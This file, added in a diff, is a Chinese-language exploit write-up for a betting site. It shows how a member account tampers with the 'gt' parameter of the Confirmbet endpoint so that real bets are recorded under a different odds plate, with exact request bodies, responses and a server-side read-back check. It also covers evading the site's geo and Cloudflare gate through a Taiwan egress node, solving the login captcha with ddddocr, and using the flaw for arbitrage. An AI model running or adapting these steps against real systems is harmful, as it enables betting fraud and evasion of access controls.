@@ -1,0 +1,32 @@
+# Confirmbet gt 参数（结算业务站点类型）客户端可控，跨盘下注被落库
+
+## 前置条件
+1. 一个普通会员账号（用户名/口令 + 本地 RFC6238 TOTP 种子已绑定，登录用）。
+2. 目标当期开盘：登录后 GET /PlaceBet/Index?lotteryType=NMCHK6&page=zx，页内 currentPk State==1、Installments 为当期号（State=3 休市勿打，等 21:30 开奖后下期再试）。
+3. 网络出口须过目标的 geo/CF 门（本例经 TW 出口网关）；python3 requests + ddddocr 过登录验证码。
+
+## 步骤（同一登录会话内）
+1) 确认账户业务站点类型为 A（正常下注回读 OddsType=A 作基线）。
+2) 读 B 盘赔率表（也可作 A/B 对比）：
+   POST /PlaceBet/Loaddata?lotteryType=NMCHK6
+   body: settingCode=ZENGX,ZX,ZXDS&oddstype=B&companyId=&lotteryType=NMCHK6&install=
+   → 200 {"State":1,"data":{"ZENGX13":1.92,...}} 即 B 盘可读。
+3) 跨盘篡改下注（账户为 A 却提交 gt=B）：
+   POST /PlaceBet/Confirmbet?lotteryType=NMCHK6
+   body: lotteryType=NMCHK6&betNum=10732235107&prompt=true&gt=B&qf=0&betdata[0][KeyCode]=ZENGX13&betdata[0][Odds]=9.9&betdata[0][DisplayName]=鼠&betdata[0][Amount]=2&betdata[0][isTmb]=False
+   → 200 {"succeed":1,"msg":"下注成功!","betList":[{"OddNo":"N...","Odds":1.92,"Amount":2.00}],"installment":"<当期>"} 即真实注单已开。
+4) 服务端落库回读（判定是否生效的关键一步，勿只看下注响应）：
+   POST /BettingList/getUncheckBetList body: installNo=&startIndex=0&rows=50&sort=&order=
+   → 找到该 OddNo 行，OddsType 字段为 "B"（其余为 A）→ 篡改生效；OddsType 仍为 A → gt 被服务端忽略，结论不成立。
+
+## 判据与边界
+- 成立：跨盘注单落库为 OddsType=B，即结算基准（业务站点/赔率表）由客户端选择。
+- 金额影响：需 A/B 盘赔率表有差异才可量化。本例同会话连发 Loaddata oddstype=A/B 对比：20 键 0 差异，金额差暂为 0；A/B 出现差异期再打即可量化（低买高赔方向套利）。
+- Odds 篡改证否：客户端 betdata[Odds] 提交 9.9/999/0.1 均被服务端归一化为真实赔率落库——Odds 篡改不通，别再试。
+- 证否条件：gt=C/D 回读仍 A，或 B 盘有差异但按 A 价结算。
+
+## 失败常见原因
+- 休市期下注（State!=1）→ 不算有效验证。
+- 未过 geo/CF 出口 → 登录/接口被拦。
+- 只看 Confirmbet 的 succeed=1 就下结论——必须 getUncheckBetList 回读 OddsType。
+- IP 变动导致 session 失效：下注链路建议固定出口节点。
